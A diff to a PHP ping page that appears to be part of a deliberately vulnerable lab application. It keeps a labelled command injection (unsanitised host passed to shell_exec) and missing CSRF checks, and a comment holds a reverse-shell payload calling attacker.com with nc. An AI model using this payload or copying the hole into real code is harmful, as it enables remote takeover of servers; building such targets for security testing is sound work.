@@ -9,6 +9,8 @@ session_start();
 if (!isset($_SESSION['user'])) { header('Location: /login.php'); exit; }
 require_once __DIR__ . '/config.php';
 
+set_time_limit(15); // ป้องกัน worker hang ระหว่าง scan
+
 $host   = $_GET['host'] ?? '';
 $output = '';
 
@@ -22,8 +24,9 @@ if ($host !== '') {
     // Payload: | nc attacker.com 4444 -e /bin/sh
 
     // VULNERABLE: No CSRF token validation
-    $cmd    = "ping -c 4 " . $host; // VULNERABLE: Command Injection
-    $output = shell_exec($cmd);     // VULNERABLE: shell_exec with unsanitised input
+    // timeout 10 ป้องกัน scanner hang — Command Injection ยังใช้งานได้ปกติ
+    $cmd    = "timeout 10 ping -c 4 -W 2 " . $host; // VULNERABLE: Command Injection
+    $output = shell_exec($cmd);                      // VULNERABLE: shell_exec with unsanitised input
 
     log_action($_SESSION['user'], "Ping executed: $cmd");
 }
